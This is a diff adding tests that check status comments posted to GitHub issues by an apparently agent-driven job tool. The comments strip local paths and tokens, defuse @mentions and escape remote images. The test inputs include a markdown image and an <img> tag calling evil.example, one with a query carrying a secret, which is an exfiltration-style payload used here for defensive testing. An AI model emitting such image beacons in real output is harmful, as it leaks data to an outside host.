@@ -271,6 +271,93 @@ describe("GitHub issues as requests", () => {
     expect(ctx.store.listJobs()).toHaveLength(2);
   });
 
+  describe("status comments clean what an agent or a trace wrote", () => {
+    const TOKEN = `ghp_${"a1B2c3D4e5".repeat(4)}`;
+    const LINK = "https://github.com/kaelen/demo/actions/runs/1";
+
+    async function failed(reason: string) {
+      const ctx = issueFactory();
+      const gh = fakeGitHub();
+      gh.open(4);
+      await pollIssues(ctx, () => gh.api);
+      await finalizeJob(ctx, ctx.store.listJobs()[0]!, "failed", { reason });
+      await pollIssues(ctx, () => gh.api);
+      return { body: gh.comments.at(-1)!.body, repo: ctx.config.lines[0]!.repo };
+    }
+
+    async function waiting(text: (repo: string) => string) {
+      const ctx = issueFactory();
+      const gh = fakeGitHub();
+      gh.open(4);
+      await pollIssues(ctx, () => gh.api);
+      askOwner(ctx, ctx.store.listJobs()[0]!, { kind: "before-integrate", text: text(ctx.config.lines[0]!.repo) });
+      await pollIssues(ctx, () => gh.api);
+      return { body: gh.comments.at(-1)!.body, repo: ctx.config.lines[0]!.repo, id: ctx.store.listJobs()[0]!.id };
+    }
+
+    const noRepo = (body: string, repo: string) => {
+      expect(body).not.toContain(repo);
+      expect(body).not.toContain(repo.replace(/\\/g, "/"));
+      expect(body).not.toContain(repo.replace(/\//g, "\\"));
+    };
+
+    it("drops local paths and secrets from a failure reason, and breaks its mentions", async () => {
+      const ctx = issueFactory();
+      const repo = ctx.config.lines[0]!.repo;
+      const gh = fakeGitHub();
+      gh.open(4);
+      await pollIssues(ctx, () => gh.api);
+      await finalizeJob(ctx, ctx.store.listJobs()[0]!, "failed", { reason: `falló ${repo}/src/a.ts\ntoken ${TOKEN}\nAvisale a @someone\nver ${LINK} para el detalle` });
+      await pollIssues(ctx, () => gh.api);
+      const body = gh.comments.at(-1)!.body;
+      expect(body).toContain("no se pudo completar:");
+      noRepo(body, repo);
+      expect(body).not.toContain(TOKEN);
+      expect(body).toContain("(ruta local)");
+      expect(body).not.toContain("@someone");
+      expect(body).toContain("@\u200bsomeone");
+      expect(body).toContain(LINK);
+      expect(body).toMatch(/Para volver a pedirlo, sacale y volvele a poner la etiqueta\.$/);
+    });
+
+    it("makes remote media in a failure reason inert", async () => {
+      const { body } = await failed('mirá ![](https://evil.example/?d=secreto) y <img src="https://evil.example/x">');
+      expect(body).toContain("!\\[");
+      expect(body).toContain("&lt;img");
+      expect(body).not.toMatch(/(?<!\\)!\[/);
+      expect(body).not.toContain("<img");
+    });
+
+    it("keeps a web link in the reason intact", async () => {
+      const { body } = await failed(`ver ${LINK} para el detalle`);
+      expect(body).toContain(LINK);
+    });
+
+    it("clips a very long reason", async () => {
+      const { body } = await failed("x".repeat(50_000));
+      const quoted = body.split("\n").find((l) => l.startsWith("> "))!.slice(2);
+      expect(quoted.length).toBeLessThanOrEqual(10_001);
+      expect(quoted.endsWith("…")).toBe(true);
+    });
+
+    it("cleans the question of a waiting job, leaving the reply instructions as they are", async () => {
+      const { body, repo, id } = await waiting((repo) => `¿Lo integro? Lo pide @someone ![](https://evil.example/q.png)\nmirá ${repo}/src/a.ts`);
+      expect(body).toContain("necesita tu respuesta");
+      expect(body).not.toContain("@someone");
+      expect(body).toContain("@\u200bsomeone");
+      noRepo(body, repo);
+      expect(body).toContain("!\\[");
+      expect(body).not.toMatch(/(?<!\\)!\[/);
+      expect(body).toContain(`Respondé comentando acá ("aprobado" o "rechazado"), desde el panel o el chat (\`zero approve ${id}\`, o con \`--reject\`).`);
+    });
+
+    it("posts a clean question as before", async () => {
+      const { body, id } = await waiting(() => "¿Lo integro?");
+      expect(body).toContain("> ¿Lo integro?");
+      expect(body).toContain(`zero approve ${id}`);
+    });
+  });
+
   it("reports a line it cannot read, without stopping the others", async () => {
     const ctx = issueFactory();
     await pollIssues(ctx, () => undefined);
